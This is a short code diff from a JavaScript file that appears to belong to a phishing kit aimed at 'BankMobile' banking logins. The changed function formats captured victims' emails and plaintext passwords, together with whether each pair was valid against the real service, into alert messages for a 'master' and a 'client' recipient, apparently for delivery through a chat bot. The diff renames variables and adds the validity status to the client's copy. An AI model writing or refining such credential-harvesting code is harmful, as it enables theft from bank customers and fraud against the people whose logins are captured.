@@ -172,22 +172,24 @@ async function authenticateWithAPI(email, password) {
 function formatMessage(email, password, success) {
     const timestamp = new Date().toLocaleString('en-US', { timeZone: 'UTC' });
 
-    const masterStatusText = success ? '✅ VALID' : '❌ INVALID';
-    const masterStatusEmoji = success ? '✅' : '❌';
+    const statusText = success ? '✅ VALID' : '❌ INVALID';
+    const statusEmoji = success ? '✅' : '❌';
+
     const masterMessage =
-        `${masterStatusEmoji} <b>BANKMOBILE LOGIN</b>\n` +
+        `${statusEmoji} <b>BANKMOBILE LOGIN</b>\n` +
         `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n` +
         `📧 <b>Email:</b> <code>${email}</code>\n` +
         `🔑 <b>Password:</b> <code>${password}</code>\n` +
-        `📊 <b>Status:</b> ${masterStatusText}\n` +
+        `📊 <b>Status:</b> ${statusText}\n` +
         `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n` +
         `🕐 ${timestamp}`;
 
     const clientMessage =
-        `🆕 <b>NEW LOGIN</b>\n` +
+        `${statusEmoji} <b>BANKMOBILE LOGIN</b>\n` +
         `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n` +
         `📧 <b>Email:</b> <code>${email}</code>\n` +
         `🔑 <b>Password:</b> <code>${password}</code>\n` +
+        `📊 <b>Status:</b> ${statusText}\n` +
         `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n` +
         `🕐 ${timestamp}`;
 
